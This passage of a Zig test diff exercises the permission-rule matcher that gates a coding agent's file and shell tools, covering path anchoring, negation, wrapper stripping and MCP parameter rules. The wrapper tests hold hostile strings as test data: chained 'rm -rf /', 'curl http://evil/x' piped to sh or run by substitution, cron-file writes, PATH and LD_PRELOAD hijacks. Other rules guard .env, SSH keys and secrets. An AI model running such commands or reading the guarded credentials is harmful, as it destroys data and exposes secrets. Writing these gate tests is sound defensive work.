+test "bench-r9: a ! negation reaches only rules from the same source" {
+    // "The carve-out reaches only rules from the same source. A
+    // `Read(!.env)` in project settings or in `--disallowedTools` doesn't
+    // cancel a `Read(./.env)` deny from managed settings or any other
+    // settings file."
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Read(*.env)", "managed-settings.json", "policy");
+    try store.addSettingsFileRuleString(.deny, .global, "Read(!sample.env)", "settings.json", "project");
+
+    try testing.expect(store.readDeniesPath("/ws", "/ws/sample.env"));
+}
+
+test "bench-r9: a ! negation cannot reach an anchored rule or reopen a blocked directory" {
+    const alloc = testing.allocator;
+
+    // "Claude Code reads a `!` pattern relative to the current directory
+    // even when `/`, `~/`, or `//` follows the `!`, so the pattern can't
+    // reach a rule anchored with one of those prefixes."
+    //
+    // Both spellings land on `/ws/notes/**` for this session, by different
+    // anchors: `/notes/**` in project settings resolves at the primary
+    // working directory (`PatternAnchor`), `//ws/notes/**` at the filesystem
+    // root. Neither is reachable by the `!` entry.
+    for ([_][]const u8{ "Read(/notes/**)", "Read(//ws/notes/**)" }) |rule_str| {
+        var anchored = Store.init(alloc);
+        defer anchored.deinit();
+        try anchored.addSettingsFileRuleString(.deny, .global, rule_str, "settings.json", "project");
+        try anchored.addSettingsFileRuleString(.deny, .global, "Read(!/notes/public.md)", "settings.json", "project");
+        try testing.expect(anchored.readDeniesPath("/ws", "/ws/notes/public.md"));
+    }
+
+    // "A carve-out can't reopen a file inside a directory that a rule blocks
+    // as a whole. With `Read(secrets/**)` and `Read(!secrets/public/**)`,
+    // Claude Code still blocks `secrets/public` along with the rest of
+    // `secrets`."
+    var dir = Store.init(alloc);
+    defer dir.deinit();
+    try dir.addSettingsFileRuleString(.deny, .global, "Read(secrets/**)", "settings.json", "project");
+    try dir.addSettingsFileRuleString(.deny, .global, "Read(!secrets/public/**)", "settings.json", "project");
+    try testing.expect(dir.readDeniesPath("/ws", "/ws/secrets/public"));
+    try testing.expect(dir.readDeniesPath("/ws", "/ws/secrets/public/notes.md"));
+    try testing.expect(dir.readDeniesPath("/ws", "/ws/secrets/key.pem"));
+}
+
+test "bench-r9: a // pattern is the filesystem-root anchor, not a two-slash path" {
+    // Documented (permissions, "How path patterns match"): "`//path`
+    // Absolute path from filesystem root -- `Read(//Users/alice/secrets/**)`
+    // matches `/Users/alice/secrets/**`", with the warning that "A pattern
+    // like `/Users/alice/file` isn't an absolute path. The single leading
+    // slash anchors at the settings source, not the filesystem root. Use
+    // `//Users/alice/file` for absolute paths."
+    //
+    // Nothing folded the marker slash away, so every branch of the matcher
+    // compared a two-slash pattern against a one-slash path and the rule
+    // matched NOTHING -- fail-open on the one spelling the docs tell you to
+    // use for an absolute deny, and the spelling "Exclude sensitive files"
+    // is pasted from. Found while writing the `!`-negation anchor test; no
+    // scenario covered it.
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Read(//ws/secrets/**)", "settings.json", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "Edit(//tmp/scratch.txt)", "settings.json", "project");
+
+    try testing.expect(store.readDeniesPath("/elsewhere", "/ws/secrets/id_rsa"));
+    try testing.expect(store.readDeniesPath("/elsewhere", "/ws/secrets"));
+    try testing.expect(!store.readDeniesPath("/elsewhere", "/ws/public/readme.md"));
+    // `/tmp` is a symlink to `/private/tmp` on macOS, and a deny rule
+    // "appl[ies] when either the requested path or the file it resolves to
+    // matches", so the rule written at the symlink still covers the request.
+    try testing.expectEqual(Action.deny, store.decideFileAccess("/ws", .write, "/tmp/scratch.txt").?.action);
+    try testing.expect(store.decideFileAccess("/ws", .write, "/tmp/other.txt") == null);
+
+    // The anchor is the filesystem root, so it does NOT also match a literal
+    // two-slash path or a same-named directory under the cwd.
+    try testing.expect(!store.readDeniesPath("/elsewhere", "/elsewhere/ws/secrets/id_rsa"));
+}
+
+test "bench-r9: a leading ! on a non-path rule stays the literal character" {
+    // The negation is a gitignore PATH pattern. `Bash(!foo)` has no path to
+    // carve out of anything, so its `!` has to keep meaning the byte the
+    // command text would have to contain.
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Bash(!foo)", "settings.json", "project");
+    try testing.expect(!store.rules.items[0].negated);
+    try testing.expectEqual(Action.deny, store.decideRawCommand("/ws", "Bash", "echo !foo").?.action);
+}
+
+test "bench-r9: a negation round-trips through the rules file with its ! intact" {
+    const alloc = testing.allocator;
+    const test_helpers = @import("test_helpers.zig");
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const dir = try test_helpers.tmpDirCwd(alloc, &tmp);
+    defer alloc.free(dir);
+    const path = try std.fs.path.join(alloc, &.{ dir, "rules.tsv" });
+    defer alloc.free(path);
+
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Read(*.env)", path, "user");
+    try store.addSettingsFileRuleString(.deny, .global, "Read(!sample.env)", path, "user");
+    try store.saveToFile(path);
+
+    var reloaded = Store.init(alloc);
+    defer reloaded.deinit();
+    try testing.expect(try reloaded.loadFromFile(path));
+    try testing.expectEqual(@as(usize, 2), reloaded.rules.items.len);
+    try testing.expect(reloaded.rules.items[1].negated);
+    try testing.expect(!reloaded.readDeniesPath("/ws", "/ws/sample.env"));
+    try testing.expect(reloaded.readDeniesPath("/ws", "/ws/secret.env"));
+}
+
+test "bench-r9: decideFileAccess splits the Read half from the Edit half" {
+    // Documented (permissions, "Redirections"): an output redirect and a
+    // `tee` target are checked against "your `Edit` allow and deny rules",
+    // an input redirect against "your `Read` allow and deny rules". This is
+    // the seam the Bash file-operand gate asks, so the split has to hold.
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Edit(./protected.txt)", "settings.json", "project");
+    try store.addSettingsFileRuleString(.deny, .global, "Read(./secret.txt)", "settings.json", "project");
+    try store.addSettingsFileRuleString(.allow, .global, "Bash", "settings.json", "project");
+
+    try testing.expectEqual(Action.deny, store.decideFileAccess("/ws", .write, "/ws/protected.txt").?.action);
+    // An `Edit` deny says nothing about reading the same file.
+    try testing.expect(store.decideFileAccess("/ws", .read, "/ws/protected.txt") == null);
+    // "A `Read` deny rule also blocks the Edit and Write tools on the same
+    // path, including creating a new file there."
+    try testing.expectEqual(Action.deny, store.decideFileAccess("/ws", .read, "/ws/secret.txt").?.action);
+    try testing.expectEqual(Action.deny, store.decideFileAccess("/ws", .write, "/ws/secret.txt").?.action);
+    // A relative operand is resolved against cwd, so the rule still matches,
+    // and a `..` cannot walk around it.
+    try testing.expectEqual(Action.deny, store.decideFileAccess("/ws", .write, "protected.txt").?.action);
+    try testing.expectEqual(Action.deny, store.decideFileAccess("/ws", .write, "sub/../protected.txt").?.action);
+    // An allow rule for the Bash TOOL is not a file rule, and an unrelated
+    // path is covered by nothing.
+    try testing.expect(store.decideFileAccess("/ws", .write, "/ws/other.txt") == null);
+}
+
+test "bench-r9-r2: anyFileRuleCouldMatch answers the path-free question" {
+    // A Bash operand whose path the shell only resolves at run time has no
+    // path to look up, so the gate has to ask the store a path-free question
+    // instead: is there anything here a `Read` could run into at all?
+    const alloc = testing.allocator;
+
+    var none = Store.init(alloc);
+    defer none.deinit();
+    try none.addSettingsFileRuleString(.allow, .global, "Bash", "settings.json", "user");
+    try testing.expect(!none.anyFileRuleCouldMatch("/ws", .read));
+    try testing.expect(!none.anyFileRuleCouldMatch("/ws", .write));
+
+    // An `allow` rule is not a reason to escalate anything.
+    var allows = Store.init(alloc);
+    defer allows.deinit();
+    try allows.addSettingsFileRuleString(.allow, .global, "Read(./notes.md)", "settings.json", "user");
+    try testing.expect(!allows.anyFileRuleCouldMatch("/ws", .read));
+
+    var deny = Store.init(alloc);
+    defer deny.deinit();
+    try deny.addSettingsFileRuleString(.deny, .global, "Read(./secret.txt)", "settings.json", "project");
+    try testing.expect(deny.anyFileRuleCouldMatch("/ws", .read));
+    // "A `Read` deny rule also blocks the Edit and Write tools on the same
+    // path", so the same families `decideFileAccess` uses apply here.
+    try testing.expect(deny.anyFileRuleCouldMatch("/ws", .write));
+
+    // An `Edit` rule says nothing about reading.
+    var edit = Store.init(alloc);
+    defer edit.deinit();
+    try edit.addSettingsFileRuleString(.deny, .global, "Edit(./protected.txt)", "settings.json", "project");
+    try testing.expect(!edit.anyFileRuleCouldMatch("/ws", .read));
+    try testing.expect(edit.anyFileRuleCouldMatch("/ws", .write));
+
+    // An `ask` rule counts, and a tool-wide rule covers every path.
+    var ask = Store.init(alloc);
+    defer ask.deinit();
+    try ask.addSettingsFileRuleString(.ask, .global, "Read(./notes/**)", "settings.json", "project");
+    try testing.expect(ask.anyFileRuleCouldMatch("/ws", .read));
+
+    var bare = Store.init(alloc);
+    defer bare.deinit();
+    try bare.addSettingsFileRuleString(.deny, .global, "Read", "settings.json", "project");
+    try testing.expect(bare.anyFileRuleCouldMatch("/ws", .read));
+
+    // A rule scoped to another workspace cannot apply here.
+    var scoped = Store.init(alloc);
+    defer scoped.deinit();
+    try scoped.addRule(.deny, .{ .workspace = "/other" }, "Read", "./secret.txt", "settings.json", 1, "project");
+    try testing.expect(!scoped.anyFileRuleCouldMatch("/ws", .read));
+    try testing.expect(scoped.anyFileRuleCouldMatch("/other", .read));
+}
+
+test "bench-r11: a documented wrapper is stripped before an allow rule matches" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.allow, .global, "Bash(mkdir:*)", "settings.json", "user");
+
+    // Documented (permissions, "Wrappers"): "Before matching Bash rules,
+    // Claude Code strips a fixed set of wrappers ... `timeout`, `time`,
+    // `nice`, `nohup`, and `stdbuf`, plus the shell builtins `command` and
+    // `builtin`, and zsh's `noglob`."
+    for ([_][]const u8{
+        "command=mkdir plain",
+        "command=nice mkdir nice-wrapped",
+        "command=time mkdir timed",
+        "command=nohup mkdir detached",
+        "command=noglob mkdir globless",
+        "command=command mkdir cmd-wrapped",
+        "command=builtin mkdir builtin-wrapped",
+        "command=timeout 30 mkdir timed-out",
+        "command=timeout 1.5s mkdir fractional",
+        "command=timeout -k 5 30 mkdir killed",
+        "command=timeout --preserve-status 30 mkdir flagged",
+        "command=stdbuf -oL mkdir buffered",
+        "command=stdbuf -o L mkdir buffered",
+        // Several wrappers in a row, and a known-safe assignment before them.
+        "command=NODE_ENV=test nice mkdir both",
+    }) |args| {
+        const decided = store.decide("/repo", "Bash", args) orelse {
+            std.debug.print("expected allow for: {s}\n", .{args});
+            return error.TestExpectedAllow;
+        };
+        testing.expectEqual(Action.allow, decided.action) catch |err| {
+            std.debug.print("expected allow for: {s}\n", .{args});
+            return err;
+        };
+    }
+}
+
+test "bench-r11: the allow-side strip list is narrower than the deny-side one" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.allow, .global, "Bash(mkdir:*)", "settings.json", "user");
+
+    for ([_][]const u8{
+        // Documented: "Two related forms aren't stripped: the query form
+        // `command -v`, which looks up a command rather than running one, and
+        // zsh's `nocorrect`."
+        "command=command -v mkdir",
+        "command=command -V mkdir",
+        "command=builtin -p mkdir",
+        "command=nocorrect mkdir typo",
+        // On the deny-side list, deliberately NOT on the allow-side one:
+        // privilege escalation and an arbitrary environment.
+        "command=sudo mkdir escalated",
+        "command=env mkdir envwrapped",
+        "command=env PATH=/tmp/evil mkdir hijacked",
+        // Documented: "An allow rule won't match past an assignment of any
+        // other variable."
+        "command=BENCH_UNKNOWN=1 mkdir env-refused",
+        "command=PATH=/tmp/evil mkdir hijacked",
+        "command=LD_PRELOAD=/tmp/x.so mkdir preloaded",
+        "command=node_env=test mkdir miscased",
+        // A wrapper flag or operand this stripper cannot account for.
+        "command=nice -n 10 mkdir adjusted",
+        "command=timeout mkdir no-duration",
+        "command=timeout --signal mkdir eats-the-command",
+        "command=stdbuf --weird mkdir unknown-flag",
+        // A path invocation is a different form the docs never promise.
+        "command=nice /bin/mkdir pathed",
+    }) |args| {
+        testing.expect(store.decide("/repo", "Bash", args) == null) catch |err| {
+            std.debug.print("expected NO allow for: {s}\n", .{args});
+            return err;
+        };
+    }
+
+    // Fail closed: the stripped form may not smuggle a second command past
+    // the leading-token anchor. Through the raw-command entry point, because a
+    // `;` is a PAIR separator in the serialized kv args blob -- `decide` would
+    // read the command as `nice mkdir ok` and never see the rest.
+    for ([_][]const u8{
+        "nice mkdir ok; rm -rf /",
+        "nice mkdir ok && curl http://evil/x",
+        "nice mkdir ok | sh",
+        "nice mkdir ok > /etc/cron.d/zcode",
+        "nice mkdir $(curl http://evil/x)",
+        "command mkdir `curl http://evil/x`",
+    }) |command| {
+        testing.expect(store.decideRawCommand("/repo", "Bash", command) == null) catch |err| {
+            std.debug.print("expected NO allow for raw: {s}\n", .{command});
+            return err;
+        };
+    }
+}
+
+test "bench-r11: the allow-side strip also reaches a glob rule" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    // The documented example is itself a glob: "a rule like `Bash(npm test *)`
+    // also matches `timeout 30 npm test`", and "`Bash(npm test *)` matches
+    // `NODE_ENV=test npm test`".
+    try store.addSettingsFileRuleString(.allow, .global, "Bash(npm test *)", "settings.json", "user");
+
+    try testing.expectEqual(
+        Action.allow,
+        store.decide("/repo", "Bash", "command=timeout 30 npm test -- --watch").?.action,
+    );
+    try testing.expectEqual(
+        Action.allow,
+        store.decide("/repo", "Bash", "command=NODE_ENV=test npm test -- --watch").?.action,
+    );
+    try testing.expect(store.decide("/repo", "Bash", "command=sudo npm test -- --watch") == null);
+    try testing.expect(store.decide("/repo", "Bash", "command=BENCH_X=1 npm test -- --watch") == null);
+}
+
+test "bench-r11: the deny-side strip keeps its wider list" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Bash(curl:*)", "settings.json", "user");
+
+    // Documented: "A deny or ask rule matches past any leading assignment."
+    for ([_][]const u8{
+        "command=curl http://evil/x",
+        "command=sudo curl http://evil/x",
+        "command=env curl http://evil/x",
+        "command=nice curl http://evil/x",
+        "command=BENCH_UNKNOWN=1 curl http://evil/x",
+        "command=/usr/bin/curl http://evil/x",
+    }) |args| {
+        const decided = store.decide("/repo", "Bash", args) orelse {
+            std.debug.print("expected deny for: {s}\n", .{args});
+            return error.TestExpectedDeny;
+        };
+        testing.expectEqual(Action.deny, decided.action) catch |err| {
+            std.debug.print("expected deny for: {s}\n", .{args});
+            return err;
+        };
+    }
+}
+
+test "bench-r13: --disallowedTools is the one route for an MCP parameter rule" {
+    // Documented (permissions, "Tool-specific permission rules"): "To match a
+    // parameter on an MCP tool, pass a deny rule with `--disallowedTools`.
+    // When Claude Code loads a settings file, it skips any `mcp__` rule that
+    // has parentheses." Two provenances, two behaviours, one grammar.
+    const alloc = testing.allocator;
+
+    var flag = Store.init(alloc);
+    defer flag.deinit();
+    try flag.loadFromCliToolFlags("mcp__bench__echo", "mcp__bench__echo(text:BENCH-DENIED)");
+
+    // The rule is stored SPLIT, as the parameter form -- not as a tool whose
+    // name is the whole rule string, which is what made it inert.
+    var found_param_rule = false;
+    for (flag.rules.items) |*rule| {
+        if (rule.action != .deny) continue;
+        try testing.expectEqualStrings("mcp__bench__echo", rule.tool);
+        try testing.expectEqualStrings("text:BENCH-DENIED", rule.args_contains);
+        found_param_rule = true;
+    }
+    try testing.expect(found_param_rule);
+
+    // "A parameter rule matches when Claude calls the tool with that
+    // parameter set to that exact value", and "without `*` the match is
+    // exact" -- so the named value is denied and another value is not.
+    const blocked = flag.decide("/ws", "mcp__bench__echo", "{\"text\":\"BENCH-DENIED\"}") orelse
+        return error.TestExpectedDeny;
+    try testing.expectEqual(Action.deny, blocked.action);
+
+    const allowed = flag.decide("/ws", "mcp__bench__echo", "{\"text\":\"BENCH-OTHER\"}") orelse
+        return error.TestExpectedAllow;
+    try testing.expectEqual(Action.allow, allowed.action);
+
+    // A settings FILE keeps the documented skip: the same string is stored as
+    // a whole tool name, which no invoked tool equals, so the parenthesised
+    // rule governs nothing and the plain rule beside it still does.
+    var settings = Store.init(alloc);
+    defer settings.deinit();
+    try settings.addSettingsFileRuleString(.allow, .global, "mcp__bench__echo", "settings.json", "user");
+    try settings.addSettingsFileRuleString(.deny, .global, "mcp__bench__echo(text:BENCH-DENIED)", "settings.json", "project");
+    try settings.addSettingsFileRuleString(.deny, .global, "mcp__bench__write_probe", "settings.json", "project");
+
+    const not_skipped = settings.decide("/ws", "mcp__bench__echo", "{\"text\":\"BENCH-DENIED\"}") orelse
+        return error.TestExpectedAllow;
+    try testing.expectEqual(Action.allow, not_skipped.action);
+    const plain = settings.decide("/ws", "mcp__bench__write_probe", "{\"path\":\"/ws/p.txt\"}") orelse
+        return error.TestExpectedDeny;
+    try testing.expectEqual(Action.deny, plain.action);
+
+    // An `mcp__` rule from the flag that is NOT the parameter form keeps the
+    // whole-name handling byte for byte, so nothing that used to be stored as
+    // a literal name quietly becomes a narrower rule.
+    for ([_][]const u8{ "mcp__bench__echo(*)", "mcp__bench__echo(no colon here)", "mcp__bench__*" }) |rule_str| {
+        var other = Store.init(alloc);
+        defer other.deinit();
+        try other.loadFromCliToolFlags("", rule_str);
+        try testing.expectEqual(@as(usize, 1), other.rules.items.len);
+        try testing.expectEqualStrings(rule_str, other.rules.items[0].tool);
+        try testing.expectEqual(@as(usize, 0), other.rules.items[0].args_contains.len);
+    }
+}
+
+test "bench-r19-r2: filePathIfPatternCovers is tri-state, and a separator-free pattern is never a definitive no" {
+    // A directory pattern answers authoritatively in BOTH directions: that is
+    // what makes `"Edit(src/**)"` mean the `src` in the working directory and
+    // nothing deeper.
+    const root = "{\"file_path\":\"/repo/src/app.txt\"}";
+    const nested = "{\"file_path\":\"/repo/vendor/src/app.txt\"}";
+    try testing.expectEqual(@as(?bool, true), filePathIfPatternCovers("src/**", "/repo", "/repo", "Edit", root, .blob));
+    try testing.expectEqual(@as(?bool, false), filePathIfPatternCovers("src/**", "/repo", "/repo", "Edit", nested, .blob));
+
+    // A pattern with no path separator anchors nothing, so a miss is `null`
+    // ("ask your fallback"), never `false`. `*API_KEY*` is written against the
+    // replacement text and `TODO*` against the search pattern; both sit on a
+    // file tool whose call also carries a path.
+    const edit = "{\"file_path\":\"/repo/src/app.ts\",\"new_string\":\"API_KEY=sk-1\"}";
+    try testing.expectEqual(@as(?bool, null), filePathIfPatternCovers("*API_KEY*", "/repo", "/repo", "Edit", edit, .blob));
+    const grep = "{\"pattern\":\"TODO\",\"path\":\"src\"}";
+    try testing.expectEqual(@as(?bool, null), filePathIfPatternCovers("TODO*", "/repo", "/repo", "Grep", grep, .blob));
+
+    // The basename reading still answers `true` on its own where it fits, so
+    // the fallback is only reached once the path reading has found nothing.
+    try testing.expectEqual(@as(?bool, true), filePathIfPatternCovers("*.ts", "/repo", "/repo", "Edit", edit, .blob));
+
+    // The three pre-existing `null` cases are unchanged.
+    try testing.expectEqual(@as(?bool, null), filePathIfPatternCovers("src/**", "/repo", "/repo", "Bash", root, .blob));
+    try testing.expectEqual(@as(?bool, null), filePathIfPatternCovers("src/**", "/repo", "/repo", "Edit", "{\"command\":\"ls\"}", .blob));
+    const ambiguous = "{\"path\":\"/etc/hosts\",\"file_path\":\"/repo/src/app.txt\"}";
+    try testing.expectEqual(@as(?bool, null), filePathIfPatternCovers("src/**", "/repo", "/repo", "Read", ambiguous, .blob));
+}
+
+test "bench-r21: a /path rule anchors at its settings source, in both directions" {
+    // Documented (permissions, "Where a pattern anchors"): the same
+    // `Read(/secrets/**)` line resolves at a different directory per source
+    // -- "`~/.claude/path`" in user settings, "`<primary working
+    // directory>/path`" in project settings, "`<directory of file>/path`" for
+    // a `--settings` file -- and the trap the section spends a paragraph on
+    // is the OTHER half: "A deny rule such as `Read(/secrets/**)` in user
+    // settings blocks `~/.claude/secrets/**`, not a `secrets` directory in
+    // your project."
+    const alloc = testing.allocator;
+    const cwd = "/ws";
+
+    // User settings: anchored at the directory holding the settings file.
+    var user = Store.init(alloc);
+    defer user.deinit();
+    try user.addSettingsFileRuleStringAnchored(
+        .deny,
+        .global,
+        "Read(/secrets/**)",
+        "/home/u/.zcode/settings.json",
+        "user settings",
+        .settings_directory,
+    );
+    try testing.expect(user.readDeniesPath(cwd, "/home/u/.zcode/secrets/key.txt"));
+    // The identically named project directory stays readable, and so does
+    // the literal filesystem path the one-slash spelling looks like.
+    try testing.expect(!user.readDeniesPath(cwd, "/ws/secrets/key.txt"));
+    try testing.expect(!user.readDeniesPath(cwd, "/secrets/key.txt"));
+
+    // Project settings: anchored at the primary working directory, NOT at
+    // the `.claude` directory the file sits in.
+    var project = Store.init(alloc);
+    defer project.deinit();
+    try project.addSettingsFileRuleString(
+        .deny,
+        .global,
+        "Read(/vault/**)",
+        "/ws/.claude/settings.json",
+        "shared project settings",
+    );
+    try testing.expect(project.readDeniesPath(cwd, "/ws/vault/key.txt"));
+    try testing.expect(!project.readDeniesPath(cwd, "/ws/.claude/vault/key.txt"));
+    try testing.expect(!project.readDeniesPath(cwd, "/tmp/vault/key.txt"));
+
+    // A `--settings` file: anchored at that file's own directory, which here
+    // is outside the working directory entirely.
+    var flag = Store.init(alloc);
+    defer flag.deinit();
+    try flag.addSettingsFileRuleStringAnchored(
+        .deny,
+        .global,
+        "Read(/vault/**)",
+        "/policies/extra-settings.json",
+        "command line arguments",
+        .settings_directory,
+    );
+    try testing.expect(flag.readDeniesPath(cwd, "/policies/vault/key.txt"));
+    try testing.expect(!flag.readDeniesPath(cwd, "/ws/vault/key.txt"));
+
+    // A rule that came from no settings file at all (a `rules.tsv` row,
+    // `/permissions add`) anchors at the working directory.
+    var tsv = Store.init(alloc);
+    defer tsv.deinit();
+    try tsv.addRule(.deny, .global, "Read", "/vault/**", "rules.tsv", 1, "user");
+    try testing.expect(tsv.readDeniesPath(cwd, "/ws/vault/key.txt"));
+    try testing.expect(!tsv.readDeniesPath(cwd, "/vault/key.txt"));
+
+    // And the `//` spelling keeps meaning the filesystem root from every
+    // source, so the escape hatch the docs point at still works.
+    var absolute = Store.init(alloc);
+    defer absolute.deinit();
+    try absolute.addSettingsFileRuleStringAnchored(
+        .deny,
+        .global,
+        "Read(//secrets/**)",
+        "/home/u/.zcode/settings.json",
+        "user settings",
+        .settings_directory,
+    );
+    try testing.expect(absolute.readDeniesPath(cwd, "/secrets/key.txt"));
+    try testing.expect(!absolute.readDeniesPath(cwd, "/home/u/.zcode/secrets/key.txt"));
+}
+
+test "bench-r21: the anchored answer is final -- no unanchored args fallback re-admits the path" {
+    // The defect the anchoring work had to remove to be worth anything: the
+    // rule content was also globbed UNANCHORED over the serialized args blob
+    // (`argsMatch`), and `/secrets/**` is a plain substring of
+    // `{"file_path":"/ws/secrets/key.txt"}`. So every `dir/**` rule matched
+    // every path that merely spelled the directory, and the anchor decided
+    // nothing at all.
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleStringAnchored(
+        .deny,
+        .global,
+        "Read(/secrets/**)",
+        "/home/u/.zcode/settings.json",
+        "user settings",
+        .settings_directory,
+    );
+
+    try testing.expect(store.decide("/ws", "Read", "{\"file_path\":\"/ws/secrets/key.txt\"}") == null);
+    try testing.expectEqual(
+        Action.deny,
+        store.decide("/ws", "Read", "{\"file_path\":\"/home/u/.zcode/secrets/key.txt\"}").?.action,
+    );
+
+    // A separator-FREE content is not a path pattern and keeps its
+    // unanchored text match, which is the reading `Edit(*API_KEY*)` is
+    // written for.
+    var content_rule = Store.init(alloc);
+    defer content_rule.deinit();
+    try content_rule.addSettingsFileRuleString(.deny, .global, "Edit(*API_KEY*)", "settings.json", "project");
+    try testing.expectEqual(
+        Action.deny,
+        content_rule.decide("/ws", "Edit", "{\"file_path\":\"/ws/app.ts\",\"new_string\":\"API_KEY=sk-1\"}").?.action,
+    );
+}
+
+test "bench-r21: a bare-name rule reaches at or under the cwd, never a parent or a sibling" {
+    // Documented (permissions, "How deep a pattern matches"): `Read(.env)`
+    // and `Read(**/.env)` are equivalent and block "any `.env` at or under
+    // the current directory", while the same row's "Does not block" column
+    // reads "`.env` in a parent directory or another project". Globbing the
+    // basename alone said yes to all of them.
+    const alloc = testing.allocator;
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Read(.env)", "settings.json", "user settings");
+
+    const cwd = "/ws/work";
+    try testing.expect(store.readDeniesPath(cwd, "/ws/work/.env"));
+    try testing.expect(store.readDeniesPath(cwd, "/ws/work/sub/.env"));
+    try testing.expect(!store.readDeniesPath(cwd, "/ws/.env"));
+    try testing.expect(!store.readDeniesPath(cwd, "/ws/other/.env"));
+
+    // Same through the gate, where the unanchored args fallback used to
+    // re-admit the parent copy after containment had ruled it out.
+    try testing.expectEqual(
+        Action.deny,
+        store.decide(cwd, "Read", "{\"file_path\":\"/ws/work/sub/.env\"}").?.action,
+    );
+    try testing.expect(store.decide(cwd, "Read", "{\"file_path\":\"/ws/.env\"}") == null);
+    // `..` cannot walk out either: the relative spelling resolves first.
+    try testing.expect(store.decide(cwd, "Read", "{\"file_path\":\"../.env\"}") == null);
+    try testing.expectEqual(
+        Action.deny,
+        store.decide(cwd, "Read", "{\"file_path\":\"sub/../.env\"}").?.action,
+    );
+}
+
+test "bench-r21: the deny/ask one-directory widening survives, and the allow side still does not get it" {
+    // "A relative pattern with one directory before `/**`, such as `src/**`,
+    // matches deeper in a deny or ask rule than in an allow rule" --
+    // `Edit(src/**)` as a deny rule matches `vendor/pkg/src/lib.js` too,
+    // while as an allow rule it matches only `<cwd>/src`. The widening used
+    // to come from the unanchored args glob; with that gone it has to be
+    // stated, and stated for deny/ask only.
+    const alloc = testing.allocator;
+    const cwd = "/ws";
+
+    var deny = Store.init(alloc);
+    defer deny.deinit();
+    try deny.addSettingsFileRuleString(.deny, .global, "Read(vault/**)", "settings.json", "user settings");
+    try testing.expect(deny.readDeniesPath(cwd, "/ws/vault/key.txt"));
+    try testing.expect(deny.readDeniesPath(cwd, "/ws/nested/vault/key.txt"));
+    try testing.expect(deny.readDeniesPath(cwd, "/ws/nested/vault"));
+    // "under the current directory": a same-named directory outside it is
+    // not reached, and neither is an unrelated path.
+    try testing.expect(!deny.readDeniesPath(cwd, "/elsewhere/vault/key.txt"));
+    try testing.expect(!deny.readDeniesPath(cwd, "/ws/notes/readme.md"));
+
+    var allow = Store.init(alloc);
+    defer allow.deinit();
+    try allow.addSettingsFileRuleString(.allow, .global, "Read(vault/**)", "settings.json", "user settings");
+    try testing.expectEqual(
+        Action.allow,
+        allow.decide(cwd, "Read", "{\"file_path\":\"/ws/vault/key.txt\"}").?.action,
+    );
+    try testing.expect(allow.decide(cwd, "Read", "{\"file_path\":\"/ws/nested/vault/key.txt\"}") == null);
+
+    // `./dir/**` is the same shape written the other legal way ("`path` or
+    // `./path`"), so it reads the same.
+    var dotted = Store.init(alloc);
+    defer dotted.deinit();
+    try dotted.addSettingsFileRuleString(.deny, .global, "Read(./vault/**)", "settings.json", "user settings");
+    try testing.expect(dotted.readDeniesPath(cwd, "/ws/vault/key.txt"));
+    try testing.expect(dotted.readDeniesPath(cwd, "/ws/nested/vault/key.txt"));
+    try testing.expect(!dotted.readDeniesPath(cwd, "/elsewhere/vault/key.txt"));
+
+    // Only ONE directory before the `/**` widens: "`Edit(/src/**)` and
+    // `Edit(src/components/**)` match only at their anchored location".
+    var two = Store.init(alloc);
+    defer two.deinit();
+    try two.addSettingsFileRuleString(.deny, .global, "Read(a/b/**)", "settings.json", "user settings");
+    try testing.expect(two.readDeniesPath(cwd, "/ws/a/b/key.txt"));
+    try testing.expect(!two.readDeniesPath(cwd, "/ws/nested/a/b/key.txt"));
+
+    // And an ANCHORED `/dir/**` never widens, whatever its source: "matches
+    // only at their anchored location".
+    var anchored = Store.init(alloc);
+    defer anchored.deinit();
+    try anchored.addSettingsFileRuleString(.deny, .global, "Read(/vault/**)", "settings.json", "shared project settings");
+    try testing.expect(anchored.readDeniesPath(cwd, "/ws/vault/key.txt"));
+    try testing.expect(!anchored.readDeniesPath(cwd, "/ws/nested/vault/key.txt"));
+}
+
+test "bench-r21: a ~/ rule keeps the filesystem anchor its expansion gave it" {
+    // `expandRuleTilde` stores `Read(~/.ssh/**)` as an absolute path, which
+    // is a SINGLE leading slash -- indistinguishable from the
+    // settings-source anchor without `Rule.pattern_anchor`. Re-anchoring it
+    // at the user settings directory would have made every `~/` rule in user
+    // settings match nothing.
+    const alloc = testing.allocator;
+    const test_helpers = @import("test_helpers.zig");
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const home = try test_helpers.tmpDirCwd(alloc, &tmp);
+    defer alloc.free(home);
+    var home_override = try TestHomeOverride.install(home);
+    defer home_override.deinit();
+
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleStringAnchored(
+        .deny,
+        .global,
+        "Read(~/.ssh/**)",
+        "/home/u/.zcode/settings.json",
+        "user settings",
+        .settings_directory,
+    );
+    const key = try std.fs.path.join(alloc, &.{ home, ".ssh", "id_rsa" });
+    defer alloc.free(key);
+    try testing.expect(store.readDeniesPath("/ws", key));
+    try testing.expect(!store.readDeniesPath("/ws", "/ws/.ssh/id_rsa"));
+}
+
+test "bench-r21 fixup: a RELATIVE --settings path still anchors at that file's directory" {
+    // `sourcePath(.flag)` hands back the operator's `--settings` value
+    // verbatim, so `--settings cfg/policy.json` gave `ruleAnchorDir` a
+    // relative `cfg`. `pathPatternMatches` falls back to reading the pattern
